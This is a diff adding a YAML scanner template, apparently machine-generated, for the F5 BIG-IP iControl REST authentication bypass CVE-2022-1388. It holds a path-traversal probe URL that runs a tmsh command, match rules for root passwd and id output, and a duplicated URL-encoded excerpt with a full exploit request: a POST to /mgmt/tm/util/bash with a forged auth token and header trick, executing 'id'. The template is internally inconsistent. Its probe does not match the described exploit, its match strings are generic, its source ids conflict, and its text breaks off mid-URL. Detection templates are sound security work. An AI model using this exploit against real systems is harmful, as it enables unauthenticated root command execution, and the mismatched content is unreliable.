@@ -1,0 +1,127 @@
+Id:
+VulnIde: 'vuln-Tss-19927'
+Name: 'F5BIG-IPiControlREST身份认证绕过漏洞CVE-2022-1388'
+CVEId: 'CVE-2022-1388'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/tmui/login.jsp/..;/tmui/locallb/workspace/tmshCmd.jsp?command=list+auth+user+admin'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】F5BIG-IPiControlREST身份认证绕过漏洞CVE-2022-1388
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EF5 BIG-IP iControl REST身份认证绕过漏洞 CVE-2022-1388%3C/h1%3E
+  %3Ch1%3EF5 BIG-IP iControl REST身份认证绕过漏洞 CVE-2022-1388%3C/h1%3E
+  %3Ch2%3E漏洞描述%3C/h2%3E
+  %3Cp%3EBIG-IP 是 F5 公司的一款应用交付服务是面向以应用为中心的世界先进技术。借助 BIG-IP 应用程序交付控制器保持应用程序正常运行。BIG-IP 本地流量管理器 (LTM) 和 BIG-IP DNS 能够处理应用程序流量并保护基础设施。未经身份验证的攻击者可以通过管理端口或自身 IP 地址对 BIG-IP 系统进行网络访问，执行任意系统命令、创建或删除文件或禁用服务。%3C/p%3E
+  %3Ch2%3E漏洞影响%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E11.6.1-16.1.2
+  %3C/pre%3E
+  %3Ch2%3E网络测绘%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eicon_hash="-335242539"
+  %3C/pre%3E
+  %3Ch2%3E漏洞复现%3C/h2%3E
+  %3Cp%3E登录页面%3C/p%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101616178727.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E发送请求包(Host设为localhost)%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /mgmt/tm/util/bash HTTP/1.1
+  Host: localhost
+  Authorization: Basic YWRtaW46
+  X-F5-Auth-Token: a
+  Connection: close, X-F5-Auth-Token
+  Content-Length: 39
+  {"command":"run","utilCmdArgs":"-c id"}
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101616965688.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E文件读取：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://your-ip/tmui/login.j
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-60712）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=160712
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101616178727.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101616965688.png
+  https://github.com/jheeree/CVE-2022-1388-checker/blob/main/CVE-2022-1388.sh
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: F5BIG-IPiControlREST身份认证绕过漏洞CVE-2022-1388
+    Description: |
+      【语料描述】F5BIG-IPiControlREST身份认证绕过漏洞CVE-2022-1388
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EF5 BIG-IP iControl REST身份认证绕过漏洞 CVE-2022-1388%3C/h1%3E
+      %3Ch1%3EF5 BIG-IP iControl REST身份认证绕过漏洞 CVE-2022-1388%3C/h1%3E
+      %3Ch2%3E漏洞描述%3C/h2%3E
+      %3Cp%3EBIG-IP 是 F5 公司的一款应用交付服务是面向以应用为中心的世界先进技术。借助 BIG-IP 应用程序交付控制器保持应用程序正常运行。BIG-IP 本地流量管理器 (LTM) 和 BIG-IP DNS 能够处理应用程序流量并保护基础设施。未经身份验证的攻击者可以通过管理端口或自身 IP 地址对 BIG-IP 系统进行网络访问，执行任意系统命令、创建或删除文件或禁用服务。%3C/p%3E
+      %3Ch2%3E漏洞影响%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E11.6.1-16.1.2
+      %3C/pre%3E
+      %3Ch2%3E网络测绘%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eicon_hash="-335242539"
+      %3C/pre%3E
+      %3Ch2%3E漏洞复现%3C/h2%3E
+      %3Cp%3E登录页面%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101616178727.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E发送请求包(Host设为localhost)%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /mgmt/tm/util/bash HTTP/1.1
+      Host: localhost
+      Authorization: Basic YWRtaW46
+      X-F5-Auth-Token: a
+      Connection: close, X-F5-Auth-Token
+      Content-Length: 39
+      {"command":"run","utilCmdArgs":"-c id"}
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250524/1748101616965688.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E文件读取：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://your-ip/tmui/login.j
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-60712）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-60712)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-60712). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
